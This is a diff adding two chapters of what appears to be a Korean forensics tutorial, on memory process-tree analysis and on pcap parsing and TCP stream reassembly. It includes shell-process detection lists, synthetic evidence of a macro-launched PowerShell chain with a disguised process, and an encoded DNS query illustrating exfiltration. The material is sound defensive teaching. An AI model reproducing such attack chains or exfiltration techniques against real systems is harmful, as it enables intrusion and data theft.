+        <span class="k">if</span> (pid <span class="k">is</span> <span class="k">None</span> <span class="k">and</span> parent_missing) <span class="k">or</span> r[<span class="s">"ppid"</span>] == pid:
+            <span class="p">print</span>(<span class="s">"  "</span> * depth + <span class="s">f"{r['name']} (PID {r['pid']}, {r['created'][11:]} UTC)"</span>)
+            tree(r[<span class="s">"pid"</span>], depth + <span class="num">1</span>)
+
+
+<span class="p">print</span>(<span class="s">"[프로세스 트리]"</span>)
+tree()
+
+OFFICE = {<span class="s">"winword.exe"</span>, <span class="s">"excel.exe"</span>, <span class="s">"powerpnt.exe"</span>}
+SHELLS = {<span class="s">"cmd.exe"</span>, <span class="s">"powershell.exe"</span>, <span class="s">"wscript.exe"</span>, <span class="s">"mshta.exe"</span>}
+KNOWN = {<span class="s">"system"</span>, <span class="s">"smss.exe"</span>, <span class="s">"wininit.exe"</span>, <span class="s">"services.exe"</span>, <span class="s">"lsass.exe"</span>, <span class="s">"svchost.exe"</span>, <span class="s">"explorer.exe"</span>,
+         <span class="s">"winword.exe"</span>, <span class="s">"cmd.exe"</span>, <span class="s">"powershell.exe"</span>, <span class="s">"chrome.exe"</span>}
+<span class="p">print</span>(<span class="s">"\n[점검 결과]"</span>)
+<span class="k">for</span> r <span class="k">in</span> rows:
+    name, parent = r[<span class="s">"name"</span>].lower(), by_pid.get(r[<span class="s">"ppid"</span>])
+    pname = parent[<span class="s">"name"</span>].lower() <span class="k">if</span> parent <span class="k">else</span> <span class="k">None</span>
+    <span class="k">if</span> name <span class="k">in</span> SHELLS <span class="k">and</span> pname <span class="k">in</span> OFFICE:
+        <span class="p">print</span>(<span class="s">f"- {r['name']} (PID {r['pid']})의 부모가 {parent['name']}: 문서가 셸을 띄움"</span>)
+    <span class="k">if</span> name == <span class="s">"svchost.exe"</span> <span class="k">and</span> pname != <span class="s">"services.exe"</span>:
+        <span class="p">print</span>(<span class="s">f"- svchost.exe (PID {r['pid']})의 부모가 services.exe가 아님"</span>)
+    <span class="k">if</span> name <span class="k">not</span> <span class="k">in</span> KNOWN:
+        <span class="p">print</span>(<span class="s">f"- 낯선 프로세스 이름 {r['name']} (PID {r['pid']}): 정상 이름 svchost.exe와 한 글자 차이"</span> <span class="k">if</span> <span class="s">"svch"</span> <span class="k">in</span> name <span class="k">else</span> <span class="s">f"- 낯선 프로세스 {r['name']}"</span>)
+    <span class="k">if</span> name <span class="k">in</span> SHELLS <span class="k">and</span> pname == <span class="s">"svch0st.exe"</span>:
+        <span class="p">print</span>(<span class="s">"- 위장 이름 프로세스의 자식 셸"</span>)
+<span class="p">print</span>(<span class="s">"- lsass.exe 개수:"</span>, <span class="p">sum</span>(r[<span class="s">"name"</span>].lower() == <span class="s">"lsass.exe"</span> <span class="k">for</span> r <span class="k">in</span> rows), <span class="s">"(정상은 1개)"</span>)</pre>
+<pre class="output" data-run="false">[프로세스 트리]
+System (PID 4, 00:58:02 UTC)
+  smss.exe (PID 360, 00:58:02 UTC)
+    wininit.exe (PID 480, 00:58:04 UTC)
+      services.exe (PID 592, 00:58:05 UTC)
+        svchost.exe (PID 744, 00:58:07 UTC)
+      lsass.exe (PID 608, 00:58:05 UTC)
+explorer.exe (PID 3120, 00:59:40 UTC)
+  WINWORD.EXE (PID 4120, 01:20:51 UTC)
+    cmd.exe (PID 4388, 01:21:05 UTC)
+      powershell.exe (PID 4412, 01:21:06 UTC)
+        svch0st.exe (PID 4460, 01:21:15 UTC)
+  chrome.exe (PID 5012, 01:05:30 UTC)
+
+[점검 결과]
+- cmd.exe (PID 4388)의 부모가 WINWORD.EXE: 문서가 셸을 띄움
+- 낯선 프로세스 이름 svch0st.exe (PID 4460): 정상 이름 svchost.exe와 한 글자 차이
+- lsass.exe 개수: 1 (정상은 1개)</pre>
+    <p>이 점검으로 <code>WINWORD.EXE → cmd.exe → powershell.exe → svch0st.exe</code> 사슬과 위장 이름이 드러납니다. 위의 netscan 표와 합치면 <b>PID 4460이 203.0.113.50:443에 ESTABLISHED</b>로 붙어 있습니다. 이 한 줄로 "언제(01:21:15 UTC = KST 10:21:15) 누가 어디로 접속했는가"의 가설이 세워지고, 4·5장의 타임라인·히스토리 시각과도 맞춰 볼 수 있습니다. (이 장의 윈도 사건은 같은 시간대에 맞춘 별개의 합성 예시입니다.)</p>
+    <div class="tip"><b>의심 → 추출 → 확인</b>수상한 프로세스를 찾았다면 ① <code>windows.malfind</code>로 실행 가능한 의심 영역을 찾고 ② <code>windows.dumpfiles</code>·<code>procdump</code>로 실행 파일을 꺼내 ③ 해시를 계산해 해시 평판 조회나 격리된 샌드박스 분석으로 넘깁니다. 파일 자체를 외부 서비스에 올리기 전에는 사건 정보가 유출되지 않는지 먼저 확인합니다. 꺼낸 파일은 <b>실행하지 않고</b> 격리 환경에서만 다룹니다(1장).</div>
+
+    <h3 id="memory-limit"><span class="num">6-4</span>메모리 증거의 한계</h3>
+    <ul>
+      <li><b>스냅숏일 뿐</b>입니다. 덤프를 뜬 순간 이후의 일, 이미 덮어써진 영역은 알 수 없습니다.</li>
+      <li><b>수집이 메모리를 바꿉니다</b>. 도구를 실행하면 메모리에 올라가고, 수집하는 동안 시스템이 계속 돌아 값이 일관되지 않을 수 있습니다(smearing).</li>
+      <li><b>심볼과 버전</b>이 맞아야 해석됩니다. 운영체제 빌드에 맞는 심볼(Windows는 PDB, Linux는 ISF)이 없으면 플러그인이 동작하지 않습니다.</li>
+      <li><b>메모리에서 사라진 것은 못 찾습니다</b>. 스왑으로 밀려난 페이지는 <code>pagefile.sys</code>를 같이 봐야 합니다.</li>
+      <li><b>개인정보가 풍부합니다</b>. 비밀번호, 메시지, 웹 세션이 섞여 있어 접근 권한과 보관 기간을 엄격히 관리합니다.</li>
+    </ul>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>"낯선 프로세스 이름 = 악성"으로 단정한다 → 백신·제조사 도구도 낯설 수 있습니다. 경로, 서명, 부모, 네트워크를 같이 봅니다.</li>
+      <li>시각을 로컬로 읽는다 → Volatility의 시각은 대부분 UTC입니다.</li>
+      <li>한 플러그인만 보고 결론 낸다 → <code>pslist</code>와 <code>psscan</code>, <code>cmdline</code>, <code>netscan</code>을 교차합니다.</li>
+      <li>예시 출력을 실제 도구의 보장된 형식으로 믿는다 → 열 이름은 버전별로 다르므로 항상 <code>-h</code>와 실제 출력을 확인합니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. <code>windows.pslist</code>에는 없는데 <code>windows.psscan</code>에는 나타나는 프로세스는 무엇을 의미할 수 있나요?</summary><span class="ans">이미 종료되었거나 프로세스 목록에서 숨겨진(연결 리스트에서 빠진) 프로세스</span> — 숨김 시도의 단서이므로 해당 PID와 시각을 따로 조사합니다.</details>
+      <details><summary>Q2. <code>WINWORD.EXE</code>의 자식으로 <code>powershell.exe</code>가 실행 중입니다. 왜 눈여겨봐야 하나요?</summary><span class="ans">문서를 열자 셸이 실행되는 것은 정상적인 문서 작업 흐름이 아니기 때문</span> — 매크로나 악성 문서의 전형적인 흔적일 수 있으니 명령줄과 네트워크 연결을 확인합니다.</details>
+      <details><summary>Q3. PowerShell 명령줄에 <code>-enc SQBF…</code>가 있을 때 내용을 보려면?</summary><span class="ans">Base64로 디코딩한 뒤 UTF-16LE로 해석한다</span> — 파이썬이라면 <code>base64.b64decode(값).decode("utf-16-le")</code>입니다.</details>
+      <details><summary>Q4. 메모리 덤프가 디스크 이미지보다 더 먼저 수집돼야 하는 이유는?</summary><span class="ans">전원이 꺼지거나 재부팅되면 사라지는 휘발성 증거이기 때문</span> — 휘발성 순서에서 메모리는 디스크보다 위에 있습니다(1장).</details>
+    </div>
+    <div class="tip"><b>🧩 6장 미니 과제</b>① 위 <code>PSLIST</code> 예시에 <code>lsass.exe</code>를 한 줄 더 추가해 "lsass.exe 개수" 점검이 경고하도록 바꿔 보세요. ② <code>CMDLINE</code>에 평범한 프로세스를 두 줄 더하고, 임시 폴더에서 실행되는 프로세스만 골라내는 필터를 만드세요. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 중 메모리·프로세스 유형이 있으면 풀어 보고, 어떤 플러그인 결과를 근거로 삼았는지 한 줄 적습니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="memory"> 6장 완료</label>
+  </section>
+  <section class="part" id="network" data-part="network">
+    <h2>7. 네트워크와 패킷 포렌식</h2>
+    <p class="lead">네트워크 기록은 "누가 누구와 언제 무엇을 주고받았는가"를 호스트 밖에서 보여 주는 증거입니다. 패킷 캡처(pcap)는 그 대화를 바이트 단위로 남깁니다.</p>
+    <p>컴퓨터의 로그는 공격자가 지울 수 있지만, 이미 전선(또는 와이파이)을 지나간 패킷의 사본은 지울 수 없습니다. 그래서 침해 대응에서는 호스트 증거(4~6장)와 네트워크 증거를 맞춰 봅니다. 이 장은 <b>pcap 파일의 구조</b>를 읽고, 흩어진 패킷을 <b>스트림으로 재조립</b>해 HTTP 본문에서 파일을 꺼내고, 암호화된 트래픽에서 무엇이 남는지를 다룹니다. 모든 주소는 문서 예시용(<code>192.0.2.x</code>, <code>198.51.100.x</code>, <code>203.0.113.x</code>)이고, 캡처 파일은 직접 만든 합성 자료입니다.</p>
+    <div class="warn"><b>캡처도 허가가 필요합니다</b>남이 쓰는 네트워크에서 패킷을 잡으면 통신 내용(비밀번호, 메시지)을 엿보는 일이 됩니다. 내 컴퓨터의 내 트래픽, 직접 만든 실습망, 허가받은 장비에서만 캡처하고, 필요한 만큼만 저장합니다. 통신비밀보호법 등 법률의 대상이 될 수 있습니다.</div>
+
+    <h3 id="network-pcap"><span class="num">7-1</span>pcap 파일 구조</h3>
+    <p>가장 오래된 캡처 형식(libpcap, <b>pcap</b>)은 단순합니다. <b>24바이트 전역 헤더</b> 다음에 <b>[16바이트 패킷 헤더 + 패킷 바이트]</b>가 이어집니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>위치</th><th>내용</th><th>설명</th></tr>
+      <tr><td>전역 헤더 0~3</td><td>매직 <code>D4 C3 B2 A1</code></td><td>리틀 엔디언·마이크로초 시각. 바이트가 <code>A1 B2 C3 D4</code>이면 빅 엔디언. 나노초 정밀도는 <code>4D 3C B2 A1</code></td></tr>
+      <tr><td>4~7</td><td>버전(2.4)</td><td>주 버전 2바이트, 부 버전 2바이트</td></tr>
+      <tr><td>16~19</td><td>snaplen</td><td>패킷당 최대 저장 길이. 이보다 길면 잘려 저장됨</td></tr>
+      <tr><td>20~23</td><td>링크 유형</td><td>1이면 Ethernet, 105는 802.11, 113은 리눅스 cooked 등</td></tr>
+      <tr><td>패킷 헤더 0~7</td><td>초(UTC 유닉스 초) + 마이크로초</td><td>화면 표시는 도구가 로컬 시간대로 바꿈</td></tr>
+      <tr><td>패킷 헤더 8~15</td><td>저장 길이(caplen), 원래 길이</td><td>둘이 다르면 잘린 패킷</td></tr>
+    </table></div>
+    <p>요즘 Wireshark는 기본으로 <b>pcapng</b>(매직 <code>0A 0D 0D 0A</code>)를 씁니다. 여러 인터페이스, 주석, 이름 해석 정보를 담을 수 있고, 구조는 "블록" 단위입니다. 아래는 만든 합성 캡처(<code>capture.pcap</code>)를 실제 도구로 읽은 결과입니다.</p>
+<pre class="code" data-run="false">$ xxd -l 40 capture.pcap
+$ file capture.pcap
+$ tcpdump -nn -q -r capture.pcap 2&gt;&amp;1 | head -n 9
+$ tcpdump -nn -r capture.pcap 'udp port 53' 2&gt;&amp;1</pre>
+<pre class="output" data-run="false">00000000: d4c3 b2a1 0200 0400 0000 0000 0000 0000  ................
+00000010: ffff 0000 0100 0000 24b8 b469 0000 0000  ........$..i....
+00000020: 4d00 0000 4d00 0000                      M...M...
+capture.pcap: pcap capture file, microsecond ts (little-endian) - version 2.4 (Ethernet, capture length 65535)
+reading from file capture.pcap, link-type EN10MB (Ethernet)
+10:21:40.000000 IP 192.0.2.15.53211 &gt; 192.0.2.53.53: UDP, length 35
+10:21:40.012000 IP 192.0.2.53.53 &gt; 192.0.2.15.53211: UDP, length 51
+10:21:40.030000 IP 192.0.2.15.50421 &gt; 203.0.113.50.80: tcp 0
+10:21:40.041000 IP 203.0.113.50.80 &gt; 192.0.2.15.50421: tcp 0
+10:21:40.042000 IP 192.0.2.15.50421 &gt; 203.0.113.50.80: tcp 0
+10:21:40.050000 IP 192.0.2.15.50421 &gt; 203.0.113.50.80: tcp 63
+10:21:40.061000 IP 203.0.113.50.80 &gt; 192.0.2.15.50421: tcp 0
+10:21:40.070000 IP 203.0.113.50.80 &gt; 192.0.2.15.50421: tcp 57
+reading from file capture.pcap, link-type EN10MB (Ethernet)
+10:21:40.000000 IP 192.0.2.15.53211 &gt; 192.0.2.53.53: 6699+ A? files.example.net. (35)
+10:21:40.012000 IP 192.0.2.53.53 &gt; 192.0.2.15.53211: 6699 1/0/0 A 203.0.113.50 (51)
+10:21:42.000000 IP 192.0.2.15.53212 &gt; 192.0.2.53.53: 15437+ TXT? mfrggzdfmztwq2lknnwg23tpobyxe43uovwgy3z5ge4tgnzzgi3dknrtgm4d.t.example.net. (92)</pre>
+    <p>읽는 법을 정리합니다. 첫 줄의 <code>d4c3 b2a1</code>(매직) 뒤에 <code>0200 0400</code>(버전 2.4), <code>ffff 0000</code>(snaplen 65535), <code>0100 0000</code>(링크 유형 1)이 오고, <code>00000018</code>부터가 첫 패킷 헤더입니다. 그 첫 4바이트 <code>24b8 b469</code>는 리틀 엔디언 <code>0x69b4b824</code>, 즉 유닉스 시각 1773451300(2026-03-14 10:21:40 KST)입니다. 마지막 줄 DNS 질의는 <code>-nn</code>(이름·포트 해석 끔)으로 읽었습니다.</p>
+    <div class="note"><b>tcpdump 출력의 시간대</b><code>tcpdump -r</code>는 파일의 UTC 시각을 <b>읽는 컴퓨터의 시간대</b>로 보여 줍니다. 위 출력은 KST(UTC+9)이고, <code>-tt</code>를 주면 유닉스 초를 그대로 보여 줍니다. 서로 다른 시간대의 사람이 같은 파일을 보면 숫자가 다르게 보이는 이유입니다.</div>
+
+    <h3 id="network-stream"><span class="num">7-2</span>TCP 스트림 재조립</h3>
+    <p>HTTP 같은 TCP 대화는 한 덩어리가 아니라 <b>여러 패킷(세그먼트)</b>으로 쪼개져 오고, 네트워크 사정에 따라 <b>순서가 뒤바뀌거나 중복</b>됩니다. 분석은 이 조각을 시퀀스 번호(seq)로 줄 세워 다시 이어 붙이는 것에서 시작합니다. Wireshark의 "Follow TCP Stream"이 이 일을 합니다.</p>
+    <ul>
+      <li><b>연결 식별</b>: (출발지 IP, 출발지 포트, 목적지 IP, 목적지 포트) 네 값으로 방향별 흐름을 나눕니다.</li>
+      <li><b>seq</b>: 이 세그먼트의 첫 바이트가 스트림에서 몇 번째인지. SYN과 FIN은 각각 1바이트처럼 셉니다.</li>
+      <li><b>재전송</b>: 같은 seq가 또 나오면 같은 자리에 같은 데이터가 덮어쓰이게 해 한 번만 셉니다.</li>
+      <li><b>누락</b>: 이어지지 않는 구간(구멍)이 있으면 캡처 중 손실이므로 결과가 불완전하다고 표시해야 합니다.</li>
+    </ul>
+    <p>아래 코드는 위와 같은 합성 pcap(1442바이트, 프레임은 Ethernet + IPv4 + TCP/UDP이고 체크섬까지 맞춰 만든 것)을 zlib+base64 문자열로 실어 두고, 그것을 <b>직접 읽어</b> 패킷을 한 줄씩 나열한 뒤, TCP 방향별로 재조립해서 HTTP 응답·TLS 시작 부분·DNS 질의까지 해석합니다. 실제 사건에서도 이미 만들어진 pcap을 읽기만 하므로 같은 순서입니다.</p>
+<pre class="code"><span class="k">import</span> base64
+<span class="k">import</span> hashlib
+<span class="k">import</span> struct
+<span class="k">import</span> zlib
+<span class="k">from</span> datetime <span class="k">import</span> datetime, timedelta, timezone
+
+KST = timezone(timedelta(hours=<span class="num">9</span>))
+<span class="c"># 합성 캡처 파일(1442바이트)을 zlib+base64로 실어 두었다. 만든 방법은 본문 설명을 참고하고, 여기서는 읽는 쪽만 본다.</span>
+PCAP_B64 = <span class="s">"""
+eNrFlEFM02AUgF+3AXMwGQwQhkoTgQzQbWyDRFjCxBG24KDqYrgYHazrlq3tGB2MeRFNjDsY
+TYwHowdNPHkwBpEY9TABuRhjTLwQOXiEgwYxRoNG/P+2A2WLBy42efvT9P+/77239r2bm7qr
+ABVkr40NAAKt9U+mw/jeK4cC3/wSfwk19AB0AeEEZ9lMKAOKUhRtb95DG7R8O25oISQEugqC
+4Sg9WkQn/WwsSis5WsCPCAz/YAI4DVJIWEkhwgdk+CAGYwFgfKfqkaFl8jwm/AOeKZE2EAdB
+9QpGrFhmSQC0gxQ5lRhFWaHjChbhE/NfgQJQLuMtlGJ99eOk1A/jnW2UP1PepGCCmDKFOKC/
+jEgrVPn66uKyRNHd20EuK4iUpnSIsiJRqDkAVJQYORRGpvTnpVSvrzqfAvT2+EjzaMgfp82H
+gza/ORbiBd4U4xjS7fNR5lZTq1bj5keFDlLss0nuswn1WavRanAS7k87aEgaQGUUS7kvlRIr
+I4BHx/h8FL9M8eWloFIaTwJkEyatFgs50KfVHOU5geaEQ76JGN1Bhlk/Q5tRZVsPjtEcI4Q6
+sH6wkgAW+dh8+jOy/tQ2/Y+sPvIQ7Z3PXHN43N1r9Q1NnnRzrLN4pu7W2+DUzYjt6uvn7V8W
+fyorhrte1H6evoHJnp5+14Pusxew/Hv9DmqfzcprmgHIVosd/x9pqr9XqzFo0Gmtx+06gVY1
+DjUG9rFNS2gxe1xHfMnb7OykLuMUP8Lrqv/V+gZ5wFyUI+clTkh67xpWL9gC3pfniGcAtYMA
+B0T9Yx1AlZIAN/rYXUolyl2pKigsUu/SFJdod5fqysr1FZVVe6prDLV79+2vQwo9gbbWIEMl
+6AF0w9HE0OZrzceZRjmlS3LkpJSUx5J5c+YtoZkXGFtweLdmnoMNxhkmFQiyKWF8xBqNcNw4
+Y7UJMX5oIknbbQl+bJyZsKXaGNouMFwqxYRtgQgXFxjWHiCEv+eZDojfznVM/g==
+"""</span>
+pcap = zlib.decompress(base64.b64decode(PCAP_B64))
+<span class="p">print</span>(<span class="s">"pcap 크기"</span>, <span class="p">len</span>(pcap), <span class="s">"바이트, 처음 4바이트"</span>, pcap[:<span class="num">4</span>].<span class="p">hex</span>(<span class="s">" "</span>), <span class="s">"(D4 C3 B2 A1 = 리틀 엔디언 pcap)"</span>)
+
+magic, vmaj, vmin, _, _, snap, link = struct.unpack_from(<span class="s">"&lt;IHHiIII"</span>, pcap, <span class="num">0</span>)
+<span class="p">print</span>(<span class="s">f"버전 {vmaj}.{vmin}, 링크 유형 {link}(1=Ethernet), snaplen {snap}\n"</span>)
+streams, pos, no = {}, <span class="num">24</span>, <span class="num">0</span>
+<span class="k">while</span> pos &lt; <span class="p">len</span>(pcap):
+    sec, usec, caplen, _ = struct.unpack_from(<span class="s">"&lt;IIII"</span>, pcap, pos)
+    pkt, pos, no = pcap[pos + <span class="num">16</span>:pos + <span class="num">16</span> + caplen], pos + <span class="num">16</span> + caplen, no + <span class="num">1</span>
+    when = datetime.fromtimestamp(sec, KST).strftime(<span class="s">"%H:%M:%S"</span>) + <span class="s">f".{usec:06d}"</span>
+    ihl = (pkt[<span class="num">14</span>] &amp; <span class="num">15</span>) * <span class="num">4</span>
+    proto, src, dst = pkt[<span class="num">23</span>], <span class="s">"."</span>.join(<span class="p">map</span>(<span class="p">str</span>, pkt[<span class="num">26</span>:<span class="num">30</span>])), <span class="s">"."</span>.join(<span class="p">map</span>(<span class="p">str</span>, pkt[<span class="num">30</span>:<span class="num">34</span>]))
+    l4 = pkt[<span class="num">14</span> + ihl:]
+    <span class="k">if</span> proto == <span class="num">6</span>:
+        sp, dp, seq, ack, off, flags = struct.unpack_from(<span class="s">"&gt;HHIIBB"</span>, l4)
+        data = l4[(off &gt;&gt; <span class="num">4</span>) * <span class="num">4</span>:]
+        names = [n <span class="k">for</span> b, n <span class="k">in</span> ((<span class="num">2</span>, <span class="s">"SYN"</span>), (<span class="num">16</span>, <span class="s">"ACK"</span>), (<span class="num">8</span>, <span class="s">"PSH"</span>), (<span class="num">1</span>, <span class="s">"FIN"</span>)) <span class="k">if</span> flags &amp; b]
+        <span class="p">print</span>(<span class="s">f"{no:2d} {when} TCP {src}:{sp} -&gt; {dst}:{dp} {'+'.join(names):8s} seq={seq} len={len(data)}"</span>)
+        <span class="k">if</span> data:
+            streams.setdefault((src, sp, dst, dp), []).append((seq, data))
+    <span class="k">else</span>:
+        sp, dp = struct.unpack_from(<span class="s">"&gt;HH"</span>, l4)
+        <span class="p">print</span>(<span class="s">f"{no:2d} {when} UDP {src}:{sp} -&gt; {dst}:{dp} len={len(l4) - 8}"</span>)
+        <span class="k">if</span> dp == <span class="num">53</span>:
+            q, labels = <span class="num">12</span>, []
+            <span class="k">while</span> l4[<span class="num">8</span> + q]:
+                labels.append(l4[<span class="num">9</span> + q:<span class="num">9</span> + q + l4[<span class="num">8</span> + q]].decode())
+                q += l4[<span class="num">8</span> + q] + <span class="num">1</span>
+            <span class="p">print</span>(<span class="s">"   DNS 질의:"</span>, <span class="s">"."</span>.join(labels), <span class="s">"| 가장 긴 라벨"</span>, <span class="p">max</span>(<span class="p">map</span>(<span class="p">len</span>, labels)), <span class="s">"자"</span>)
+
+<span class="p">print</span>()
+<span class="k">for</span> key, segs <span class="k">in</span> streams.items():
+    base, got = <span class="p">min</span>(s <span class="k">for</span> s, _ <span class="k">in</span> segs), {}
+    <span class="k">for</span> seq, data <span class="k">in</span> segs:
+        got[seq - base] = data                         <span class="c"># 같은 위치는 덮어써 재전송을 한 번만 센다</span>
+    blob, expect = <span class="s">b""</span>, <span class="num">0</span>
+    <span class="k">for</span> off <span class="k">in</span> <span class="p">sorted</span>(got):
+        <span class="k">if</span> off != expect:
+            <span class="p">print</span>(<span class="s">f"   !! {key}: {expect}~{off} 구간 누락"</span>)
+        blob = blob[:off] + got[off]
+        expect = off + <span class="p">len</span>(got[off])
+    <span class="p">print</span>(<span class="s">f"스트림 {key[0]}:{key[1]} -&gt; {key[2]}:{key[3]}  조각 {len(segs)}개 -&gt; {len(blob)}바이트"</span>)
+    <span class="k">if</span> blob.startswith(<span class="s">b"HTTP/"</span>):
+        head, _, content = blob.partition(<span class="s">b"\r\n\r\n"</span>)
+        <span class="p">print</span>(<span class="s">"   HTTP 응답:"</span>, head.split(<span class="s">b"\r\n"</span>)[<span class="num">0</span>].decode(), <span class="s">"|"</span>, head.split(<span class="s">b"\r\n"</span>)[<span class="num">2</span>].decode())
+        <span class="p">print</span>(<span class="s">"   본문"</span>, <span class="p">len</span>(content), <span class="s">"바이트, 시그니처"</span>, content[:<span class="num">8</span>].<span class="p">hex</span>(<span class="s">" "</span>), <span class="s">"sha256"</span>, hashlib.sha256(content).hexdigest()[:<span class="num">16</span>])
+    <span class="k">elif</span> blob.startswith(<span class="s">b"GET "</span>):
+        <span class="p">print</span>(<span class="s">"   HTTP 요청:"</span>, blob.split(<span class="s">b"\r\n"</span>)[<span class="num">0</span>].decode(), <span class="s">"| Host:"</span>, blob.split(<span class="s">b"\r\n"</span>)[<span class="num">1</span>].decode()[<span class="num">6</span>:])
+    <span class="k">elif</span> blob[:<span class="num">1</span>] == <span class="s">b"\x16"</span>:                          <span class="c"># TLS 핸드셰이크: 확장 영역에서 SNI를 찾는다</span>
+        i = <span class="num">5</span> + <span class="num">4</span> + <span class="num">2</span> + <span class="num">32</span>
+        i += <span class="num">1</span> + blob[i]
+        i += <span class="num">2</span> + struct.unpack_from(<span class="s">"&gt;H"</span>, blob, i)[<span class="num">0</span>]
+        i += <span class="num">1</span> + blob[i] + <span class="num">2</span>
+        t, ln = struct.unpack_from(<span class="s">"&gt;HH"</span>, blob, i)
+        <span class="p">print</span>(<span class="s">"   TLS ClientHello, SNI ="</span>, blob[i + <span class="num">9</span>:i + <span class="num">4</span> + ln].decode() <span class="k">if</span> t == <span class="num">0</span> <span class="k">else</span> <span class="s">"(없음)"</span>)</pre>
+<pre class="output" data-run="false">pcap 크기 1442 바이트, 처음 4바이트 d4 c3 b2 a1 (D4 C3 B2 A1 = 리틀 엔디언 pcap)
+버전 2.4, 링크 유형 1(1=Ethernet), snaplen 65535
+
+ 1 10:21:40.000000 UDP 192.0.2.15:53211 -&gt; 192.0.2.53:53 len=35
+   DNS 질의: files.example.net | 가장 긴 라벨 7 자
+ 2 10:21:40.012000 UDP 192.0.2.53:53 -&gt; 192.0.2.15:53211 len=51
+ 3 10:21:40.030000 TCP 192.0.2.15:50421 -&gt; 203.0.113.50:80 SYN      seq=1000 len=0
+ 4 10:21:40.041000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 SYN+ACK  seq=5000 len=0
+ 5 10:21:40.042000 TCP 192.0.2.15:50421 -&gt; 203.0.113.50:80 ACK      seq=1001 len=0
+ 6 10:21:40.050000 TCP 192.0.2.15:50421 -&gt; 203.0.113.50:80 ACK+PSH  seq=1001 len=63
+ 7 10:21:40.061000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 ACK      seq=5001 len=0
+ 8 10:21:40.070000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 ACK+PSH  seq=5001 len=57
+ 9 10:21:40.071000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 ACK+PSH  seq=5115 len=55
+10 10:21:40.075000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 ACK+PSH  seq=5058 len=57
+11 10:21:40.300000 TCP 203.0.113.50:80 -&gt; 192.0.2.15:50421 ACK+PSH  seq=5001 len=57
+12 10:21:41.000000 TCP 192.0.2.15:50555 -&gt; 198.51.100.77:443 ACK+PSH  seq=7000 len=77
+13 10:21:42.000000 UDP 192.0.2.15:53212 -&gt; 192.0.2.53:53 len=92
+   DNS 질의: mfrggzdfmztwq2lknnwg23tpobyxe43uovwgy3z5ge4tgnzzgi3dknrtgm4d.t.example.net | 가장 긴 라벨 60 자
+
+스트림 192.0.2.15:50421 -&gt; 203.0.113.50:80  조각 1개 -&gt; 63바이트
+   HTTP 요청: GET /share/9f3a/photo.png HTTP/1.1 | Host: files.example.net
+스트림 203.0.113.50:80 -&gt; 192.0.2.15:50421  조각 4개 -&gt; 169바이트
+   HTTP 응답: HTTP/1.1 200 OK | Content-Length: 104
+   본문 104 바이트, 시그니처 89 50 4e 47 0d 0a 1a 0a sha256 9ae3d80d3f72a723
+스트림 192.0.2.15:50555 -&gt; 198.51.100.77:443  조각 1개 -&gt; 77바이트
+   TLS ClientHello, SNI = club.example.org</pre>
+    <p>이 출력에서 눈여겨볼 곳입니다.</p>
+    <ul>
+      <li><b>8~11번 패킷</b>: 서버 응답이 <code>seq=5001</code>, <code>5115</code>, <code>5058</code>, <code>5001</code> 순서로 도착했습니다. 두 번째 세그먼트(5058)가 늦게 왔고 첫 세그먼트(5001)는 <b>재전송</b>되었습니다. 줄 세우기와 중복 제거 덕에 네 조각이 169바이트 한 덩어리로 맞춰졌습니다.</li>
+      <li>6번의 요청은 63바이트이고 서버 쪽의 응답 <code>ack</code>가 요청 길이만큼 올라갑니다(ack = 1001 + 63). seq/ack가 맞물리는 것을 확인하면 중간에 빠진 패킷을 찾을 수 있습니다.</li>
+      <li>스트림 아래의 <code>HTTP 응답</code>·<code>본문</code>·<code>시그니처</code> 줄이 다음 절의 재료입니다.</li>
+    </ul>
+    <div class="warn"><b>재조립이 항상 같은 결과는 아닙니다</b>같은 위치에 서로 다른 내용이 겹쳐 오는 경우(중첩 세그먼트)를 운영체제마다 다르게 처리합니다. 침입 탐지를 피하려는 공격이 이 차이를 이용하기도 합니다. 증거로 쓸 때는 사용한 도구와 버전, 재조립 정책을 같이 기록합니다.</div>
+
+    <h3 id="network-extract"><span class="num">7-3</span>HTTP 본문에서 파일 꺼내기</h3>
+    <p>스트림이 맞춰지면 HTTP는 텍스트로 읽을 수 있는 <b>헤더</b>와 빈 줄(<code>\r\n\r\n</code>) 뒤의 <b>본문</b>으로 나뉩니다. 위 코드는 <code>Content-Length: 104</code>를 확인하고 본문 104바이트를 잘라 시그니처(<code>89 50 4e 47 …</code> = PNG)와 SHA-256 앞부분을 출력했습니다. 파일을 꺼내는 기본 절차는 이렇습니다.</p>
+    <ol>
+      <li><b>요청 확인</b>: 어떤 주소의 무엇을 받았는가(<code>GET /share/9f3a/photo.png</code>, <code>Host: files.example.net</code>).</li>
+      <li><b>응답 헤더 확인</b>: 상태 코드(200), <code>Content-Type</code>, <code>Content-Length</code> 또는 <code>Transfer-Encoding: chunked</code>, <code>Content-Encoding: gzip</code> 여부.</li>
+      <li><b>본문 추출</b>: 헤더 뒤의 바이트를 그대로 저장합니다. 청크 인코딩이면 청크 크기 줄을 빼고, gzip이면 압축을 풉니다.</li>
+      <li><b>검증</b>: 길이가 일치하는지, 시그니처가 형식과 맞는지(2장), 해시를 계산해 기록합니다(1장).</li>
+    </ol>
+    <p>실제 캡처에서는 같은 일을 도구가 해 줍니다. 아래 명령은 개념을 보이는 예시이고 이 환경에서는 실행하지 않았습니다(<code>tshark</code>가 설치되어 있지 않습니다).</p>
+<pre class="code" data-run="false">$ tshark -r capture.pcap -q -z follow,tcp,ascii,0              <span class="c"># 0번 스트림을 텍스트로 이어서 보기</span>
+$ tshark -r capture.pcap --export-objects http,out_dir          <span class="c"># HTTP로 전송된 파일을 폴더에 저장</span>
+$ tshark -r capture.pcap -Y dns -T fields -e frame.time -e dns.qry.name
+$ tshark -r capture.pcap -Y 'tls.handshake.extensions_server_name' \
+         -T fields -e ip.dst -e tls.handshake.extensions_server_name
+$ tcpflow -r capture.pcap -o flows                              <span class="c"># 스트림별 파일로 분리</span></pre>
